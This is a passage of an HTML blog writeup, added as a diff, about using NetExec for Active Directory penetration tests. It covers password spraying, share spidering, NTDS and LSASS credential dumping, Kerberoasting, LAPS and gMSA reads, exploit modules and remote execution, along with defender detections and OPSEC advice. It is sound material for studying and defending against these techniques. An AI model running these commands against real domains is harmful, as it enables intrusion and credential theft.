+nxc smb <span class="key">dc01.corp.local</span> -u users.txt -p passes.txt --no-bruteforce --continue-on-success</pre>
+  </div>
+
+  <p>The default &mdash; stop on first success &mdash; is the quiet default, and it is usually what you want: one valid credential is enough to pivot to LDAP and BloodHound and let graph theory do the rest. Reach for <code>--continue-on-success</code> only when the extra authentications are worth it, because every one of them is another <code>badPwdCount</code> increment the blue team can graph.</p>
+
+  <div class="callout gotcha">
+    <span class="callout-label">&#9888; Gotcha &#8212; this is exactly where parallel auth is dangerous</span>
+    <p>Everything in &sect;02 about widening the auth gate is <em>off the table</em> here. A spray is multi-user or multi-secret or file-driven by definition, so <code>compute_auth_concurrency</code> keeps the gate at 1 — the one-at-a-time behaviour is the feature, because it is what keeps the fail-limit counters meaningful. If you ever hand-set <code>--auth-concurrency</code> above 1 during a spray, you have removed the only thing standing between you and a wave of lockouts. Don't.</p>
+  </div>
+
+  <!-- 05 -->
+  <p class="section-num">05</p>
+  <h2 class="section-title">SMB Enumeration and the Spider</h2>
+  <p class="section-thesis"><em>The share spider is where credentials go to be found. The built-in walks SMB; the one place nxc had a gap was NFS, which is the second thing I patched.</em></p>
+
+  <p>Authenticated SMB enumeration is the bread and butter &mdash; shares, sessions, logged-on users, the RID cycle for usernames when you have even a null session:</p>
+
+  <div class="term-wrap">
+    <span class="term-label">SMB enumeration <span class="safe-badge">Read-only</span></span>
+    <pre class="term">nxc smb <span class="key">10.0.0.0/24</span> -u jdoe -p <span class="pc">'...'</span> --shares        <span class="cmt"># share list + your access</span>
+nxc smb <span class="key">10.0.0.0/24</span> -u jdoe -p <span class="pc">'...'</span> --sessions      <span class="cmt"># who is connected</span>
+nxc smb <span class="key">10.0.0.0/24</span> -u jdoe -p <span class="pc">'...'</span> --loggedon-users
+nxc smb <span class="key">10.0.0.10</span>  -u <span class="pc">''</span> -p <span class="pc">''</span> --rid-brute       <span class="cmt"># usernames from a null session</span>
+
+<span class="cmt"># filter --shares to only what you can act on</span>
+nxc smb <span class="key">10.0.0.0/24</span> -u jdoe -p <span class="pc">'...'</span> --shares --filter-shares READ WRITE</pre>
+  </div>
+
+  <p>The real prize is the spider. The lightweight built-in matches a pattern; the <code>spider_plus</code> module walks everything readable and records metadata, optionally pulling files down:</p>
+
+  <div class="term-wrap">
+    <span class="term-label">Spidering for secrets in shares</span>
+    <pre class="term"><span class="cmt"># quick, targeted: find anything named like a password in C$</span>
+nxc smb <span class="key">10.0.0.10</span> -u jdoe -p <span class="pc">'...'</span> --spider C$ --pattern <span class="pc">txt</span>
+
+<span class="cmt"># thorough: map every readable share, download under a size cap</span>
+nxc smb <span class="key">10.0.0.0/24</span> -u jdoe -p <span class="pc">'...'</span> -M spider_plus -o DOWNLOAD_FLAG=True</pre>
+  </div>
+
+  <h3 class="sub">The NFS gap I filled</h3>
+  <p>nxc's <code>spider_plus</code> is SMB-only &mdash; its <code>supported_protocols</code> list names <code>smb</code> and nothing else. But the <code>nfs</code> protocol handler already exposes directory listing and file reads, and open NFS exports are common on exactly the mixed estates where nxc earns its keep. There was a spider-shaped hole: an anonymous NFS export with no way to walk it the way you walk a share.</p>
+
+  <p>So the second patch is a new module, <code>nfs_spider_plus</code>, that does for NFS what <code>spider_plus</code> does for SMB: it walks every readable export (and any root-escape handle it is handed) over <code>READDIRPLUS</code> with cookie pagination, records per-file metadata &mdash; size, uid/gid, mode, timestamps &mdash; optionally downloads under a size cap, and writes a JSON map to an output folder. It runs against anonymous NFS, which is where the loot usually is.</p>
+
+  <div class="callout defender">
+    <span class="callout-label">Testing a protocol module without the protocol</span>
+    <p>You cannot stand up a real <code>nfsd</code> in a throwaway sandbox (it wants root and <code>/etc/exports</code>), and testing destructive or network tooling on live infrastructure is how people delete their own home directory. So the module is tested against an in-memory fake of the NFSv3 wire interface that drives the spider end-to-end. That fake found three real robustness bugs before any real server did &mdash; all hostile-server cases: an empty directory listing that indexed <code>entries[0]</code> and crashed the whole export, a pagination loop on a non-advancing cookie, and a download loop on a server that streamed past its declared size. A faithful wire fake is the way to exhaustively test a protocol module; the live run stays a lab step.</p>
+  </div>
+
+  <!-- 06 -->
+  <p class="section-num">06</p>
+  <h2 class="section-title">Harvesting Secrets, Ranked by Noise</h2>
+  <p class="section-thesis"><em>Every dump flag gets you hashes. They do not all cost the same. Pick the quietest method that reaches the secret you actually need.</em></p>
+
+  <p>This is the section cheatsheets flatten into a list of flags. In practice the choice between them is an OPSEC decision, because each touches a different part of the target and lights up a different detection:</p>
+
+  <table class="cheat">
+    <tr><th>Method</th><th>What it touches / how it reads on the wire</th></tr>
+    <tr><td>--sam</td><td>Local account hashes from the host's registry hives. Local reach only, but reliable and quiet on a box you already own.</td></tr>
+    <tr><td>--lsa</td><td>LSA secrets &amp; cached domain logons from the registry. Cached creds + service-account passwords; still host-local.</td></tr>
+    <tr><td>--ntds</td><td>The whole domain database. <code>drsuapi</code> (default) pulls it via the directory-replication protocol &mdash; you look like a domain controller asking for a sync, which is the classic DCSync signature.</td></tr>
+    <tr><td>--ntds vss</td><td>Same prize, different cost: a Volume Shadow Copy is created on the DC and the NTDS.dit is read off disk. Noisier on the host (disk + VSS events) but sidesteps the replication signature.</td></tr>
+    <tr><td>--dpapi</td><td>DPAPI-protected secrets &mdash; saved credentials, browser logins. Add <code>cookies</code> for browser cookies, <code>nosystem</code> to skip the SYSTEM-level masterkeys.</td></tr>
+    <tr><td>-M lsassy</td><td>Parses LSASS remotely for live logon secrets. Pure gold, maximum noise &mdash; this is the first thing credential-theft detections watch for.</td></tr>
+    <tr><td>-M nanodump</td><td>LSASS dump via a technique built to dodge the obvious signatures. Quieter than a naive LSASS read, still a lab-tested choice on a monitored estate.</td></tr>
+  </table>
+
+  <div class="term-wrap">
+    <span class="term-label">The two that matter most, with their options <span class="danger-badge">Admin / lab-aware</span></span>
+    <pre class="term"><span class="cmt"># DCSync-style, default method — reads as replication from the DC</span>
+nxc smb <span class="key">dc01.corp.local</span> -u da_user -p <span class="pc">'...'</span> --ntds
+
+<span class="cmt"># only enabled accounts, or a single account — less to dump, less to explain</span>
+nxc smb <span class="key">dc01.corp.local</span> -u da_user -p <span class="pc">'...'</span> --ntds --enabled
+nxc smb <span class="key">dc01.corp.local</span> -u da_user -p <span class="pc">'...'</span> --ntds --user Administrator
+
+<span class="cmt"># shadow-copy method: avoids the replication signature, writes to disk instead</span>
+nxc smb <span class="key">dc01.corp.local</span> -u da_user -p <span class="pc">'...'</span> --ntds vss</pre>
+  </div>
+
+  <div class="callout defender">
+    <span class="callout-label">The defender's view</span>
+    <p>If you run the blue side: a <code>--ntds</code> run is a DRSUAPI <code>GetNCChanges</code> from a host that is not a domain controller &mdash; that single event is one of the highest-fidelity DCSync detections you can write, and it costs nothing. <code>--ntds vss</code> trades that for Volume Shadow Copy creation and NTDS.dit file access on the DC. Alert on both. The reason the attacker has a choice of two noisy methods is that there is no quiet way to read the entire domain database, which is the point.</p>
+  </div>
+
+  <!-- 07 -->
+  <p class="section-num">07</p>
+  <h2 class="section-title">LDAP Is the Real Brain</h2>
+  <p class="section-thesis"><em>SMB gets you access; LDAP gets you the map. It is also the quietest protocol in the tool, because most of what you want is a read.</em></p>
+
+  <p>Once you hold one valid domain credential, the LDAP protocol is where the engagement actually opens up &mdash; and because these are directory reads, they are far quieter than anything that touches a host:</p>
+
+  <div class="term-wrap">
+    <span class="term-label">LDAP: the map and the kill-chain primitives <span class="safe-badge">Mostly read-only</span></span>
+    <pre class="term"><span class="cmt"># feed BloodHound — CE ingestor by default; All = every collection method</span>
+nxc ldap <span class="key">dc01.corp.local</span> -u jdoe -p <span class="pc">'...'</span> --bloodhound --collection All
+
+<span class="cmt"># roastable accounts straight to a hashcat-ready file</span>
+nxc ldap <span class="key">dc01.corp.local</span> -u jdoe -p <span class="pc">'...'</span> --kerberoasting kerb.txt
+nxc ldap <span class="key">dc01.corp.local</span> -u jdoe -p <span class="pc">'...'</span> --asreproast asrep.txt
+
+<span class="cmt"># delegation, the quiet path to privilege</span>
+nxc ldap <span class="key">dc01.corp.local</span> -u jdoe -p <span class="pc">'...'</span> --trusted-for-delegation
+nxc ldap <span class="key">dc01.corp.local</span> -u jdoe -p <span class="pc">'...'</span> --find-delegation
+
+<span class="cmt"># read secrets AD hands out to anyone with the right to read them</span>
+nxc ldap <span class="key">dc01.corp.local</span> -u jdoe -p <span class="pc">'...'</span> --gmsa     <span class="cmt"># gMSA managed passwords</span>
+nxc ldap <span class="key">dc01.corp.local</span> -u jdoe -p <span class="pc">'...'</span> --laps     <span class="cmt"># LAPS local-admin passwords (built-in, not a module)</span>
+
+<span class="cmt"># cheap triage queries</span>
+nxc ldap <span class="key">dc01.corp.local</span> -u jdoe -p <span class="pc">'...'</span> --admin-count          <span class="cmt"># protected/privileged accounts</span>
+nxc ldap <span class="key">dc01.corp.local</span> -u jdoe -p <span class="pc">'...'</span> --password-never-expires</pre>
+  </div>
+
+  <p>The move that wins AD engagements is <code>--bloodhound --collection All</code> early, then <code>--kerberoasting</code> and a delegation check while the graph loads. A single roastable service account with a weak password, or one account marked <code>--trusted-for-delegation</code>, is frequently the whole path to Domain Admin &mdash; and nxc hands you both from one credential without ever touching a member host. The <code>--gmsa</code> and <code>--laps</code> reads are the quiet escalation: AD will hand a correctly-entitled account the managed password of a service account or the local-admin password of every workstation, and reading it is indistinguishable from legitimate use.</p>
+
+  <!-- 08 -->
+  <p class="section-num">08</p>
+  <h2 class="section-title">The Module System</h2>
+  <p class="section-thesis"><em>-L to see them, --options to learn one, -o KEY=value to drive it. The trap is that some modules check and some modules change — know which before you run it on anything real.</em></p>
+
+  <p>Modules are where nxc stops being a login tool and becomes an exploitation framework. Three commands are the whole interface:</p>
+
+  <div class="term-wrap">
+    <span class="term-label">Discovering and driving modules</span>
+    <pre class="term">nxc smb -L                               <span class="cmt"># list every SMB module</span>
+nxc smb -M coerce_plus --options         <span class="cmt"># what options this module takes</span>
+nxc smb <span class="key">10.0.0.10</span> -u jdoe -p <span class="pc">'...'</span> -M coerce_plus -o LISTENER=10.0.0.99</pre>
+  </div>
+
+  <p>A few that earn their place, and which half of the check/change line they fall on:</p>
+
+  <table class="cheat">
+    <tr><th>Module</th><th>What it is</th></tr>
+    <tr><td>zerologon</td><td>CVE-2020-1472 check. Credential-less. The check is safe; the exploit path resets the DC machine account password and will break the domain if left &mdash; lab only, and read the module.</td></tr>
+    <tr><td>nopac</td><td>CVE-2021-42278/42287 (sAMAccountName spoofing) check. Needs a valid user.</td></tr>
+    <tr><td>coerce_plus</td><td>Authentication coercion &mdash; PetitPotam, DFSCoerce, PrinterBug, ShadowCoerce, MS-EVEN &mdash; in one module. Defaults the <code>LISTENER</code> to localhost so a bare run generates no outbound traffic; <code>ALWAYS=true</code> runs every method instead of stopping at the first that fires.</td></tr>
+    <tr><td>ntlmv1</td><td>Detects hosts still accepting NTLMv1 &mdash; a downgrade that feeds offline cracking. A check.</td></tr>
+    <tr><td>ms17-010</td><td>EternalBlue check. Read before firing anything beyond the check.</td></tr>
+    <tr><td>maq</td><td>Reads the domain's MachineAccountQuota &mdash; one number that decides whether half the RBCD and noPAC chains are even possible. Takes no options.</td></tr>
+    <tr><td>daclread</td><td>Reads DACLs on an object &mdash; the quiet way to find the misconfigured ACE that a graph tool would also surface.</td></tr>
+  </table>
+
+  <div class="callout gotcha">
+    <span class="callout-label">&#9888; Gotcha &#8212; a module name does not tell you if it is a check or an exploit</span>
+    <p><code>zerologon</code> run plainly is a detection; the same module family can also carry the account-reset that bricks a DC. <code>resetnightmare</code> is destructive by name and by behaviour. There is no colour-coding in the CLI &mdash; <code>-M mod --options</code> and, for anything you have not run before, the module source are the only reliable way to know whether you are about to read state or change it. On a client's DC, that two-minute read is the cheapest insurance in the engagement.</p>
+  </div>
+
+  <!-- 09 -->
+  <p class="section-num">09</p>
+  <h2 class="section-title">Execution and Its Fingerprints</h2>
+  <p class="section-thesis"><em>Once a credential is Pwn3d! on a host, -x runs a command. Which --exec-method you pick decides what artefact you leave behind.</em></p>
+
+  <div class="term-wrap">
+    <span class="term-label">Command execution <span class="danger-badge">Admin</span></span>
+    <pre class="term">nxc smb <span class="key">10.0.0.10</span> -u admin -H <span class="pc">'...'</span> -x <span class="pc">whoami</span>              <span class="cmt"># cmd</span>
+nxc smb <span class="key">10.0.0.10</span> -u admin -H <span class="pc">'...'</span> -X <span class="pc">'$PSVersionTable'</span>   <span class="cmt"># powershell</span>
+
+<span class="cmt"># force a specific mechanism instead of the default fallback chain</span>
+nxc smb <span class="key">10.0.0.10</span> -u admin -H <span class="pc">'...'</span> -x <span class="pc">whoami</span> --exec-method atexec</pre>
+  </div>
+
+  <p>The three methods leave three different traces, and that is the whole basis for choosing between them:</p>
+
+  <ul class="body-list">
+    <li><strong>wmiexec</strong> &mdash; spawns via WMI (<code>Win32_Process</code> create). No service, no file, but a process-creation lineage that EDR reads easily.</li>
+    <li><strong>smbexec</strong> &mdash; creates and runs a temporary Windows <strong>service</strong>. Service-creation events (7045) are a classic lateral-movement alert.</li>
+    <li><strong>atexec</strong> &mdash; registers a <strong>scheduled task</strong>. Task-registration events are the artefact; quiet in some estates, heavily watched in others.</li>
+  </ul>
+
+  <p>Obfuscation and AMSI-bypass exist but are <strong>off by default</strong> &mdash; a deliberate choice so that a casual run does not silently alter payloads. On a monitored estate they are a lab-validated step, not a reflex, and none of this belongs on a client box without execution being explicitly in scope.</p>
+
+  <!-- 10 -->
+  <p class="section-num">10</p>
+  <h2 class="section-title">The Database Nobody Opens</h2>
+  <p class="section-thesis"><em>Every run writes to a SQLite database under ~/.nxc. Treat it as engagement state and nxc stops being a scanner and starts being memory.</em></p>
+
+  <p>This is the force-multiplier most operators walk past. nxc stores everything it learns &mdash; hosts, their roles, every credential that worked, every share &mdash; in a per-workspace SQLite database under <code>~/.nxc</code>. The <code>nxcdb</code> shell reads it back:</p>
+
+  <div class="term-wrap">
+    <span class="term-label">nxcdb: turning a scan into state</span>
+    <pre class="term">nxcdb
+<span class="pc">nxcdb &gt;</span> workspace create acme_2026      <span class="cmt"># one workspace per engagement — keeps loot separated</span>
+<span class="pc">nxcdb &gt;</span> workspace acme_2026
+<span class="pc">nxcdb (acme_2026) &gt;</span> proto smb
+<span class="pc">nxcdb (acme_2026)(smb) &gt;</span> creds           <span class="cmt"># every credential nxc has validated</span>
+<span class="pc">nxcdb (acme_2026)(smb) &gt;</span> hosts           <span class="cmt"># hosts, OS, signing, whether you own them</span>
+<span class="pc">nxcdb (acme_2026)(smb) &gt;</span> shares          <span class="cmt"># shares and your access to each</span>
+<span class="pc">nxcdb (acme_2026)(smb) &gt;</span> export shares detailed shares.csv</pre>
+  </div>
+
+  <p>The reason to care is that the database is shared across protocols. A hash you dumped from SMB is now a credential nxc knows about, and the database lets you replay it &mdash; by <code>cred_id</code> &mdash; against WinRM or MSSQL without re-typing it. Run one workspace per engagement, <code>export</code> the tables into your report at the end, and the gap between &ldquo;I scanned the thing&rdquo; and &ldquo;here is the documented state of the estate&rdquo; closes itself. The <code>--pass-pol</code> you read in &sect;04, the shares you spidered in &sect;05, the hashes from &sect;06 &mdash; it is all already in there.</p>
+
+  <!-- 11 -->
+  <p class="section-num">11</p>
+  <h2 class="section-title">Running It Like You Mean It</h2>
+  <p class="section-thesis"><em>nxc is loud by default. The difference between a professional run and a noisy one is entirely in the flags you add, not the ones you accept.</em></p>
+
+  <p>Pulling the thread through every section above, a disciplined run looks like this:</p>
+
+  <ul class="body-list">
+    <li><strong>Read before you write.</strong> <code>--pass-pol</code>, <code>--shares</code>, LDAP reads and <code>-M ...--options</code> all cost nothing and shape everything after them.</li>
+    <li><strong>Size concurrency to the task.</strong> Leave the auth gate at 1 for anything spray-shaped; widen it only for an unambiguous single-credential validity sweep, and only deliberately.</li>
+    <li><strong>Pick the quietest method that reaches the secret.</strong> LDAP reads over host dumps, <code>--sam</code> over LSASS, a targeted <code>--ntds --user</code> over the whole database, when either will do.</li>
+    <li><strong>Pace it.</strong> <code>--jitter</code> and a sane <code>--timeout</code> keep a sweep from arriving as a single burst that any rate-based detection will catch.</li>
+    <li><strong>Keep the loot in a workspace</strong>, not scattered across your shell history, and export it when you write the report.</li>
+    <li><strong>Destructive modules are lab-only until proven.</strong> The checks are safe; the exploit paths in <code>zerologon</code>, <code>resetnightmare</code> and friends are not, and a client's DC is not where you learn the difference.</li>
+  </ul>
+
+  <div class="takeaways">
+    <div class="takeaways-title">Takeaways</div>
+    <ol>
+      <li>nxc authenticates <strong>once per host</strong> and reuses the session; the login is the expensive step, so whatever gates the login gates the whole run.</li>
+      <li><code>--threads 256</code> does not parallelise authentication &mdash; a single global semaphore serialises it, and that is the correct default because it keeps a spray from locking the domain.</li>
+      <li>Widen that gate only for the one case where it is provably free: a single user with a single valid secret across many hosts. My fork makes that decision fail closed.</li>
+      <li>Credential dumping is an OPSEC choice, not a flag choice: <code>--ntds</code> reads as DCSync, <code>--ntds vss</code> writes to the DC's disk, LSASS reads are the loudest thing you can do.</li>
+      <li><strong>LDAP is the quietest and most valuable protocol</strong> &mdash; BloodHound, Kerberoasting, delegation, gMSA and LAPS all come from one credential without touching a host.</li>
+      <li>A module's name does not tell you whether it checks or changes. Read <code>--options</code>, and the source, before you run one on anything you did not build.</li>
+      <li>The <code>~/.nxc</code> database is engagement memory. One workspace per client, cross-protocol credential replay, and an <code>export</code> straight into the report.</li>
+    </ol>
+  </div>
+
+  <p style="font-size:.9rem;">I keep a private fork of NetExec for the two changes above &mdash; the adaptive auth gate and the NFS spider &mdash; part of an ongoing habit of reading the tools I lean on closely enough to improve them. The upstream project is <a href="https://github.com/Pennyw0rth/NetExec">Pennyw0rth/NetExec</a>; the canonical flag reference is the <a href="https://www.netexec.wiki/">NetExec wiki</a>, and the safe move with any flag here is to confirm it against <code>nxc &lt;protocol&gt; -h</code> on your own installed version.</p>
+
+  <div class="cta-card">
+    <h3>Is your AD estate as loud to you as it is to an attacker?</h3>
+    <p>I run authorised internal assessments that find the Kerberoastable account, the exposed NTDS path and the local-admin password reuse before someone else does &mdash; and I write the detections for what I used.</p>
+    <a class="cta-btn" href="https://s-markakis.github.io/services.html">Book a Discovery Call &rarr;</a>
+  </div>
+
+</div>
+<footer>
+  <span>&copy; 2026 S. Markakis</span>
+  <a href="https://s-markakis.github.io/blog.html">&larr; All writeups</a>
+</footer>
+<script src="../js/i18n.js" defer></script>
+<script src="../js/nav.js" defer></script>
+<script src="../js/writeup-sidebar.js" defer></script>
+<script src="../js/writeup-enhance.js" defer></script>
+</body>
+</html>
